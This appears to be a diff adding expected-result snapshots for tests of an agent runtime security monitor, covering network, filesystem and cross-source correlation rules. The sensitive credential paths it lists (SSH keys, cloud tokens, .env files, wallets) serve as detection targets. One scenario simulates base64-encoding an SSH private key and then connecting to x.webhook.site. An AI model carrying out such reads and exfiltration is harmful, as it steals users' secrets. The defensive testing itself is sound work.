+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted outbound connection: 10.0.0.5:5432",
+              "data": {
+                "remoteAddr": "10.0.0.5",
+                "remotePort": 5432,
+                "allowed": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 5,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: :80",
+              "data": {
+                "remoteAddr": "",
+                "remotePort": 80,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        }
+      ]
+    },
+    "network-ten-hosts-outside-the-allow-list-are-an-anomaly-burst": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: h1.test:443",
+              "data": {
+                "remoteAddr": "h1.test",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: h2.test:443",
+              "data": {
+                "remoteAddr": "h2.test",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 2,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: h3.test:443",
+              "data": {
+                "remoteAddr": "h3.test",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 3,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: h4.test:443",
+              "data": {
+                "remoteAddr": "h4.test",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 4,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: h5.test:443",
+              "data": {
+                "remoteAddr": "h5.test",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 5,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: h6.test:443",
+              "data": {
+                "remoteAddr": "h6.test",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 6,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: h7.test:443",
+              "data": {
+                "remoteAddr": "h7.test",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 7,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: h8.test:443",
+              "data": {
+                "remoteAddr": "h8.test",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 8,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: h9.test:443",
+              "data": {
+                "remoteAddr": "h9.test",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 9,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted outbound connection: h10.test:443",
+              "data": {
+                "remoteAddr": "h10.test",
+                "remotePort": 443,
+                "allowed": false,
+                "intercepted": true,
+                "_llmReviewRequested": true,
+                "_initialAction": "alert",
+                "_matchedRule": "anomaly-burst"
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"anomaly-burst\" matched: Intercepted outbound connection: h10.test:443 (not carried out: no enforcement executor is attached)",
+              "eventIndex": 9
+            }
+          ]
+        }
+      ]
+    },
+    "filesystem-an-ordinary-write-is-normal": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted file operation: writeFileSync /srv/app/out.txt",
+              "data": {
+                "path": "/srv/app/out.txt",
+                "operation": "writeFileSync",
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted file operation: mkdir /srv/app/cache",
+              "data": {
+                "path": "/srv/app/cache",
+                "operation": "mkdir",
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        }
+      ]
+    },
+    "filesystem-a-sensitive-write-is-a-high-violation": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted write to sensitive path: /home/agent/.bashrc (appendFileSync)",
+              "data": {
+                "path": "/home/agent/.bashrc",
+                "operation": "appendFileSync",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted write to sensitive path: /home/agent/.bashrc (appendFileSync) (not carried out: no enforcement executor is attached)",
+              "eventIndex": 0
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted write to sensitive path: /home/agent/.ssh (mkdir)",
+              "data": {
+                "path": "/home/agent/.ssh",
+                "operation": "mkdir",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted write to sensitive path: /home/agent/.ssh (mkdir) (not carried out: no enforcement executor is attached)",
+              "eventIndex": 1
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 2,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted write to sensitive path: /home/agent/.config/gcloud/credentials.db (writeFile)",
+              "data": {
+                "path": "/home/agent/.config/gcloud/credentials.db",
+                "operation": "writeFile",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted write to sensitive path: /home/agent/.config/gcloud/credentials.db (writeFile) (not carried out: no enforcement executor is attached)",
+              "eventIndex": 2
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 3,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted write to sensitive path: /srv/app/.envrc (writeFileSync)",
+              "data": {
+                "path": "/srv/app/.envrc",
+                "operation": "writeFileSync",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted write to sensitive path: /srv/app/.envrc (writeFileSync) (not carried out: no enforcement executor is attached)",
+              "eventIndex": 3
+            }
+          ]
+        }
+      ]
+    },
+    "filesystem-every-sensitive-path-on-read": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.ssh/id_rsa",
+              "data": {
+                "path": "/home/agent/.ssh/id_rsa",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.aws/credentials",
+              "data": {
+                "path": "/home/agent/.aws/credentials",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 2,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.gnupg/secring.gpg",
+              "data": {
+                "path": "/home/agent/.gnupg/secring.gpg",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 3,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.kube/config",
+              "data": {
+                "path": "/home/agent/.kube/config",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 4,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.config/gcloud/adc.json",
+              "data": {
+                "path": "/home/agent/.config/gcloud/adc.json",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 5,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.docker/config.json",
+              "data": {
+                "path": "/home/agent/.docker/config.json",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 6,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.npmrc",
+              "data": {
+                "path": "/home/agent/.npmrc",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 7,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.pypirc",
+              "data": {
+                "path": "/home/agent/.pypirc",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 8,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.git-credentials",
+              "data": {
+                "path": "/home/agent/.git-credentials",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 9,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/crypto/wallet.json",
+              "data": {
+                "path": "/home/agent/crypto/wallet.json",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 10,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.bashrc",
+              "data": {
+                "path": "/home/agent/.bashrc",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 11,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.zshrc",
+              "data": {
+                "path": "/home/agent/.zshrc",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 12,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.bash_profile",
+              "data": {
+                "path": "/home/agent/.bash_profile",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 13,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.profile",
+              "data": {
+                "path": "/home/agent/.profile",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 14,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.gitconfig",
+              "data": {
+                "path": "/home/agent/.gitconfig",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 15,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /srv/app/.env",
+              "data": {
+                "path": "/srv/app/.env",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 16,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.netrc",
+              "data": {
+                "path": "/home/agent/.netrc",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 17,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.pgpass",
+              "data": {
+                "path": "/home/agent/.pgpass",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 18,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /srv/app/config/.env.production",
+              "data": {
+                "path": "/srv/app/config/.env.production",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 19,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: .env.local",
+              "data": {
+                "path": ".env.local",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 20,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /srv/app/../../home/agent/.ssh/known_hosts",
+              "data": {
+                "path": "/srv/app/../../home/agent/.ssh/known_hosts",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        }
+      ]
+    },
+    "filesystem-an-ordinary-read-is-not-reported": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": []
+        },
+        {
+          "passedThrough": 1,
+          "timeline": []
+        },
+        {
+          "passedThrough": 1,
+          "timeline": []
+        }
+      ]
+    },
+    "filesystem-only-a-sensitive-delete-is-reported-and-it-is-critical": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "critical",
+              "description": "Intercepted deletion of sensitive path: /home/agent/.git-credentials",
+              "data": {
+                "path": "/home/agent/.git-credentials",
+                "operation": "delete",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted deletion of sensitive path: /home/agent/.git-credentials (not carried out: no enforcement executor is attached)",
+              "eventIndex": 0
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "critical",
+              "description": "Intercepted deletion of sensitive path: /home/agent/.ssh/id_ed25519",
+              "data": {
+                "path": "/home/agent/.ssh/id_ed25519",
+                "operation": "delete",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted deletion of sensitive path: /home/agent/.ssh/id_ed25519 (not carried out: no enforcement executor is attached)",
+              "eventIndex": 1
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": []
+        }
+      ]
+    },
+    "filesystem-allowed-and-excluded-directories": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted file operation: writeFileSync /srv/app/data/x.json",
+              "data": {
+                "path": "/srv/app/data/x.json",
+                "operation": "writeFileSync",
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted file operation: writeFileSync /srv/app",
+              "data": {
+                "path": "/srv/app",
+                "operation": "writeFileSync",
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 2,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted write outside allowed paths: /srv/app-secrets/key.pem",
+              "data": {
+                "path": "/srv/app-secrets/key.pem",
+                "operation": "writeFileSync",
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 3,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted write outside allowed paths: /srv/app/../app-secrets/key.pem",
+              "data": {
+                "path": "/srv/app/../app-secrets/key.pem",
+                "operation": "writeFileSync",
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 4,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted file operation: mkdir /srv/app/..hidden",
+              "data": {
+                "path": "/srv/app/..hidden",
+                "operation": "mkdir",
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 5,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "anomaly",
+              "severity": "medium",
+              "description": "Intercepted write outside allowed paths: /srv",
+              "data": {
+                "path": "/srv",
+                "operation": "mkdir",
+                "allowed": false,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": []
+        },
+        {
+          "passedThrough": 1,
+          "timeline": []
+        },
+        {
+          "passedThrough": 1,
+          "timeline": []
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 6,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "normal",
+              "severity": "info",
+              "description": "Intercepted file operation: writeFileSync /srv/app/logs-old/out.log",
+              "data": {
+                "path": "/srv/app/logs-old/out.log",
+                "operation": "writeFileSync",
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 7,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted write to sensitive path: /home/agent/.npmrc (writeFileSync)",
+              "data": {
+                "path": "/home/agent/.npmrc",
+                "operation": "writeFileSync",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted write to sensitive path: /home/agent/.npmrc (writeFileSync) (not carried out: no enforcement executor is attached)",
+              "eventIndex": 7
+            }
+          ]
+        }
+      ]
+    },
+    "cross-interceptor-a-secret-read-then-an-exfiltration-is-killed": {
+      "steps": [
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 0,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "filesystem",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted read of sensitive path: /home/agent/.ssh/id_rsa",
+              "data": {
+                "path": "/home/agent/.ssh/id_rsa",
+                "operation": "read",
+                "sensitive": true,
+                "intercepted": true
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted read of sensitive path: /home/agent/.ssh/id_rsa (not carried out: no enforcement executor is attached)",
+              "eventIndex": 0
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 1,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "violation",
+              "severity": "high",
+              "description": "Intercepted suspicious exec: base64 -- base64 /home/agent/.ssh/id_rsa",
+              "data": {
+                "binary": "base64",
+                "command": "base64 /home/agent/.ssh/id_rsa",
+                "intercepted": true,
+                "suspicious": true,
+                "adversarialPipeline": false,
+                "subcommandCount": 1
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "alert",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"high-violation\" matched: Intercepted suspicious exec: base64 -- base64 /home/agent/.ssh/id_rsa (not carried out: no enforcement executor is attached)",
+              "eventIndex": 1
+            },
+            {
+              "kind": "event",
+              "index": 2,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "process",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Cross-monitor correlation: events detected from filesystem, process within 60s window",
+              "data": {
+                "correlatedSources": [
+                  "filesystem",
+                  "process"
+                ],
+                "eventCount": 2,
+                "windowMs": 60000,
+                "correlationKey": "filesystem+process",
+                "_llmReviewRequested": true,
+                "_initialAction": "kill",
+                "_matchedRule": "critical-threat"
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "kill",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"critical-threat\" matched: Cross-monitor correlation: events detected from filesystem, process within 60s window (not carried out: no enforcement executor is attached)",
+              "eventIndex": 2
+            }
+          ]
+        },
+        {
+          "passedThrough": 1,
+          "timeline": [
+            {
+              "kind": "event",
+              "index": 3,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Intercepted connection to suspicious host: x.webhook.site:443",
+              "data": {
+                "remoteAddr": "x.webhook.site",
+                "remotePort": 443,
+                "intercepted": true,
+                "_llmReviewRequested": true,
+                "_initialAction": "kill",
+                "_matchedRule": "critical-threat"
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "kill",
+              "success": false,
+              "outcome": "not-executed",
+              "reason": "Rule \"critical-threat\" matched: Intercepted connection to suspicious host: x.webhook.site:443 (not carried out: no enforcement executor is attached)",
+              "eventIndex": 3
+            },
+            {
+              "kind": "event",
+              "index": 4,
+              "timestamp": "2026-11-30T12:00:00.000Z",
+              "source": "network",
+              "category": "threat",
+              "severity": "critical",
+              "description": "Cross-monitor correlation: events detected from filesystem, network, process within 60s window",
+              "data": {
+                "correlatedSources": [
+                  "filesystem",
+                  "network",
+                  "process"
+                ],
+                "eventCount": 3,
+                "windowMs": 60000,
+                "correlationKey": "filesystem+network+process",
+                "_llmReviewRequested": true,
+                "_initialAction": "kill",
+                "_matchedRule": "critical-threat"
+              },
+              "classifiedBy": "L0-rules"
+            },
+            {
+              "kind": "enforcement",
+              "action": "kill",
+              "success": false,
+              "outcome": "not-executed",
